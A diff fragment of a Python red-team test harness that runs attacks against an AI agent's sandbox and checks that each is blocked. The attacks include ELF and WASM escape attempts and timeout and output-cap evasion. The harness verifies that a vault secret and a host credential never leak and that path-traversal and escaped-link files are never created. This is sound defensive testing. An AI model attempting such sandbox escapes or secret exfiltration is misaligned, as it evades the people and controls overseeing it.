+                    if "state=stopped" in info2 and "pending_runs=[]" in info2:
+                        final_stopped = True
+                        break
+                    time.sleep(0.2)
+                if not final_stopped:
+                    raise RuntimeError(f"Attack 16d session {sid2} did not complete staged stop to stopped")
+
+                attacks["attack16_hostile_isolated_run_timeout_cap_escape_staged_stop"] = {
+                    "blocked": True,
+                    "timeout_state": r16a_wait.get("state"),
+                    "output_cap_bytes": 262144,
+                    "output_truncated": True,
+                    "elf_escape_denied": True,
+                    "wasm_escape_denied": True,
+                    "staged_stop_completed": True,
+                }
+
+                # Final audit chain integrity check & clean shutdown
+                audit_out = driver.run_command("audit verify", deadline)
+                am = _AUDIT_VERIFY_RE.search(audit_out)
+                if not am:
+                    raise RuntimeError(f"audit verify failed in agent-redteam: {audit_out!r}")
+                evidence["audit_verify_ok"] = True
+
+                mcp.close()
+                mcp = None
+                qmp.close()
+                qmp = None
+                driver.finish_and_exit(deadline)
+                returncode = proc.wait(timeout=max(5.0, deadline - time.monotonic()))
+            except (TimeoutError, subprocess.TimeoutExpired):
+                timed_out = True
+                proc.kill()
+                returncode = proc.wait()
+            finally:
+                if mcp is not None:
+                    mcp.close()
+                if qmp is not None:
+                    qmp.close()
+                if proc.poll() is None:
+                    proc.kill()
+                    proc.wait()
+            serial = driver.transcript()
+
+        # Verify ZERO secret leakage:
+        # 1. `/vault/secret.txt` sentinel was seeded on disk and must never appear anywhere in serial.
+        # 2. Host-bound credential secret must never appear in probe output or persisted audit files.
+        audit_blob = b""
+        for audit_path in ("/var/audit/chain.log", "/var/audit/log.txt", "/var/audit/anchor.txt"):
+            cat_audit = subprocess.run(
+                [str(mkfs_bin), "cat", str(disk_path), audit_path],
+                capture_output=True,
+                check=False,
+            )
+            if cat_audit.returncode == 0:
+                audit_blob += cat_audit.stdout
+        audit_text = audit_blob.decode("utf-8", errors="replace")
+        secret_leaked = (
+            agent_demo.VAULT_SECRET_TXT.strip() in serial
+            or agent_demo.VAULT_SECRET_TXT.strip() in audit_text
+            or REDTEAM_CRED_SECRET in a9_out
+            or REDTEAM_CRED_SECRET in audit_text
+        )
+        # Also verify hostile out-of-scope files were NEVER created!
+        for forbidden_path in ("/work/outside.txt", "/work/outside_trav.txt", "/work/escaped_move.js", "/work/escaped_link.js", "/work/guarded/forged.txt"):
+            chk = subprocess.run(
+                [str(mkfs_bin), "cat", str(disk_path), forbidden_path],
+                capture_output=True,
+                check=False,
+            )
+            if chk.returncode == 0:
+                raise RuntimeError(f"redteam forbidden file unexpectedly exists on disk: {forbidden_path}")
+
+        agent_runner._fsck_disk(mkfs_bin, disk_path)
+        evidence["fsck_ok"] = True
+        evidence["secret_leaked"] = secret_leaked
+        evidence["blocked_count"] = sum(1 for item in attacks.values() if item.get("blocked") is True)
+
+    (directory / "serial.log").write_text(serial)
+    (directory / "redteam-evidence.json").write_text(json.dumps(evidence, indent=2) + "\n")
+
+    boot_outcome = classify(returncode, timed_out, serial, metadata["build_id"])
+    ev_ok = agent_redteam_evidence.verified_evidence(evidence)
+    outcome = "success" if (boot_outcome == "success" and ev_ok) else "unexpected"
+    result = {
+        "outcome": outcome,
+        "returncode": returncode,
+        "timed_out": timed_out,
+        "elapsed_seconds": round(time.monotonic() - started, 3),
+        "timeout_seconds": timeout,
+        "command": command,
+        "build_id": metadata["build_id"],
+        "image_sha256": metadata["image_sha256"],
+        "memory_mib": mem_mib,
+        "blocked_attacks": evidence["blocked_count"],
+        "redteam_evidence_ok": ev_ok,
+    }
+    (directory / "result.json").write_text(json.dumps(result, indent=2) + "\n")
+    print(f"agent-redteam: {outcome} ({evidence['blocked_count']}/16 blocked, {result['elapsed_seconds']}s)", flush=True)
+    return result
